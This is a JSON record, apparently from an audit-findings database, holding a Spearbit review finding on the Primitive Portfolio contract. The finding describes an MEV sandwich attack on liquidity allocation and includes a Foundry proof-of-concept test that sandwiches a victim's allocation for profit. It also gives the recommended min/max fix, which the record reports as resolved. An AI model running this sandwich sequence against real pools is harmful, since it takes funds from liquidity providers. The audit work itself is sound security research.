@@ -1,0 +1,64 @@
+{
+  "error": "Categorization LLM call failed: litellm.Timeout: Timeout Error: DeepseekException - litellm.Timeout: Connection timed out after 600.0 seconds.",
+  "finding": {
+    "auditfirm_id": "6",
+    "auditfirms_auditfirm": {
+      "logo_square": "spearbit_square.png",
+      "name": "Spearbit"
+    },
+    "bookmarked": false,
+    "content": "## High Risk Vulnerability Report\n\n### Severity: High Risk\n\n### Context \n`Portfolio.sol#L295-L296`\n\n### Description\nTo allocate liquidity to a pool, a single `uint128` liquidityDelta parameter is specified. The required `deltaAsset` and `deltaQuote` token amounts are computed from the current `virtualX` and `virtualY` token reserves per liquidity (prices). An MEV searcher can sandwich the allocation transaction with swaps that move the price in an unfavorable way, such that the allocation happens at a time when the `virtualX` and `virtualY` variables are heavily skewed. The MEV searcher makes a profit, and the liquidity provider will automatically be forced to use undesired token amounts.\n\nIn the provided test case, the MEV searcher makes a profit of `2.12e18 X` and the LP uses `9.08e18 X / 1.08 Y` instead of the expected `3.08 X / 30.85 Y`. LPs will incur a loss, especially if the asset (`X`) is currently far more valuable than the quote (`Y`).\n\n```solidity\n// SPDX-License-Identifier: GPL-3.0-only\npragma solidity ^0.8.4;\n\nimport \"./Setup.sol\";\nimport \"contracts/libraries/RMM01Lib.sol\";\nimport \"forge-std/console2.sol\";\n\ncontract TestSpearbit is Setup {\n    using RMM01Lib for PortfolioPool;\n\n    // sorry, didn't know how to use the modifiers for testing 2 actors at the same time\n    function test_allocate_sandwich() public defaultConfig {\n        uint256 initialBalance = 100e18;\n        address victim = address(actor());\n        address mev = address(0x54321);\n\n        ghost().asset().prepare(address(victim), address(subject()), initialBalance);\n        ghost().quote().prepare(address(victim), address(subject()), initialBalance);\n        addGhostActor(mev);\n        setGhostActor(mev);\n        \n        vm.startPrank(mev); // need to prank here for approvals in `prepare` to work\n        ghost().asset().prepare(address(mev), address(subject()), initialBalance);\n        ghost().quote().prepare(address(mev), address(subject()), initialBalance);\n        vm.stopPrank();\n\n        vm.startPrank(victim);\n        subject().fund(ghost().asset().to_addr(), initialBalance);\n        subject().fund(ghost().quote().to_addr(), initialBalance);\n        vm.stopPrank();\n\n        vm.startPrank(mev);\n        subject().fund(ghost().asset().to_addr(), initialBalance);\n        subject().fund(ghost().quote().to_addr(), initialBalance);\n        vm.stopPrank();\n\n        // 0. some user provides initial liquidity, so MEV can actually swap in the pool\n        vm.startPrank(victim);\n        subject().multiprocess(\n            FVMLib.encodeAllocateOrDeallocate({\n                shouldAllocate: true,\n                useMax: uint8(0),\n                poolId: ghost().poolId,\n                deltaLiquidity: 10e18\n            })\n        );\n        vm.stopPrank();\n\n        // 1. MEV swaps, changing the virtualX/Y LP price (skewing the reserves)\n        vm.startPrank(mev);\n        uint128 amtIn = 6e18;\n        bool sellAsset = true;\n        uint128 amtOut = uint128(subject().getAmountOut(ghost().poolId, sellAsset, amtIn));\n        subject().multiprocess(FVMLib.encodeSwap(uint8(0), ghost().poolId, amtIn, amtOut, uint8(sellAsset ? 1 : 0)));\n        vm.stopPrank();\n\n        // 2. victim allocates\n        {\n            uint256 victim_asset_balance = ghost().balance(victim, ghost().asset().to_addr());\n            uint256 victim_quote_balance = ghost().balance(victim, ghost().quote().to_addr());\n            vm.startPrank(victim);\n            subject().multiprocess(\n                FVMLib.encodeAllocateOrDeallocate({\n                    shouldAllocate: true,\n                    useMax: uint8(0),\n                    poolId: ghost().poolId,\n                    deltaLiquidity: 10e18\n                })\n            );\n            vm.stopPrank();\n            PortfolioPool memory pool = ghost().pool();\n            (uint256 x, uint256 y) = pool.getVirtualPoolReservesPerLiquidityInWad();\n            console2.log(\"getVirtualPoolReservesPerLiquidityInWad: %s \\t %y \\t %s\", x, y);\n            victim_asset_balance -= ghost().balance(victim, ghost().asset().to_addr());\n            victim_quote_balance -= ghost().balance(victim, ghost().quote().to_addr());\n            console2.log(\n                \"victim used asset/quote for allocate: %s \\t %y \\t %s\",\n                victim_asset_balance,\n                victim_quote_balance\n            ); // w/o sandwich: 3e18 / 30e18\n        }\n\n        // 3. MEV swaps back, ending up with more tokens than their initial balance\n        vm.startPrank(mev);\n        sellAsset = !sellAsset;\n        amtIn = amtOut;\n        // @audit-issue this only works after patching Invariant.getX to use y - k. still need to reduce the amtOut a tiny bit because of rounding errors\n        amtOut = uint128(subject().getAmountOut(ghost().poolId, sellAsset, amtIn)) * (1e4 - 1) / 1e4;\n        subject().multiprocess(FVMLib.encodeSwap(uint8(0), ghost().poolId, amtIn, amtOut, uint8(sellAsset ? 1 : 0)));\n        vm.stopPrank();\n\n        uint256 mev_asset_balance = ghost().balance(mev, ghost().asset().to_addr());\n        uint256 mev_quote_balance = ghost().balance(mev, ghost().quote().to_addr());\n        assertGt(mev_asset_balance, initialBalance);\n        assertGe(mev_quote_balance, initialBalance);\n        console2.log(\n            \"MEV asset/quote profit: %s \\t %s\", \n            mev_asset_balance - initialBalance, \n            mev_quote_balance - initialBalance\n        );\n    }\n}\n```\n\n### Recommendation\nConsider adding `maxDeltaAsset` and `maxDeltaQuote` parameters to `allocate`. If any of these parameters is exceeded, revert the allocation. The same issue can happen with de-allocate; consider adding `minDeltaAsset` and `minDeltaQuote` amounts for it. If any of these parameters fall short, revert the deallocation.\n\n### Primitive\nResolved by implementing `minAmount` / `maxAmount` in PR 307.\n\n### Spearbit\nFixed.",
+    "contest_id": "",
+    "contest_link": "https://github.com/spearbit/portfolio/blob/master/pdfs/Primitive-Spearbit-Security-Review.pdf",
+    "contest_prize_txt": "",
+    "finders_count": 4,
+    "firm_logo_square": "spearbit_square.png",
+    "firm_name": "Spearbit",
+    "general_score": 0,
+    "github_link": "",
+    "id": "18739",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "M4rio.eth"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Christoph Michel"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Kurt Barry"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Sabnock"
+        }
+      }
+    ],
+    "issues_issuetagscore": [],
+    "kind": "PDF",
+    "pdf_link": "https://solodit-bucket.s3.amazonaws.com/storage/reports/spearbit/Primitive-Spearbit-Security-Review.pdf",
+    "pdf_page_from": 15,
+    "protocol_id": "822",
+    "protocol_name": "Primitive",
+    "protocols_protocol": {
+      "name": "Primitive",
+      "protocols_protocolcategoryscore": []
+    },
+    "quality_score": 0,
+    "read": false,
+    "report_date": {},
+    "slug": "liquidity-can-be-de-allocated-at-a-bad-price-spearbit-none-primitive-pdf",
+    "source_link": "https://github.com/spearbit/portfolio/blob/master/pdfs/Primitive-Spearbit-Security-Review.pdf",
+    "sponsor_link": "",
+    "sponsor_name": null,
+    "summary": "\nThis bug report deals with a vulnerability in the Portfolio.sol#L295-L296 code, which can be exploited by a malicious actor (MEV searcher) to gain a profit at the expense of the liquidity provider. The MEV searcher can sandwich the allocation transaction with swaps that move the price in an unfavorable way, allowing them to make a profit while the liquidity provider will automatically be forced to use undesired token amounts.\n\nIn the provided test case, the MEV searcher makes a profit of 2.12e18 X and the LP uses 9.08e18 X / 1.08 Y instead of the expected 3.08 X / 30.85 Y. This could lead to a loss for the LP, especially if the asset (X) is more valuable than the quote (Y).\n\nThe recommendation is to add maxDeltaAsset and maxDeltaQuote parameters to allocate, and minDeltaAsset and minDeltaQuote amounts for deallocate. If any of these parameters are exceeded or fall short, the allocation or deallocation should be reverted.\n\nThe issue has been resolved by implementing minAmount/maxAmount in PR 307 and has been fixed.",
+    "title": "Liquidity can be (de-)allocated at a bad price"
+  },
+  "generated_at": "2026-02-28T22:36:21.013244+00:00"
+}
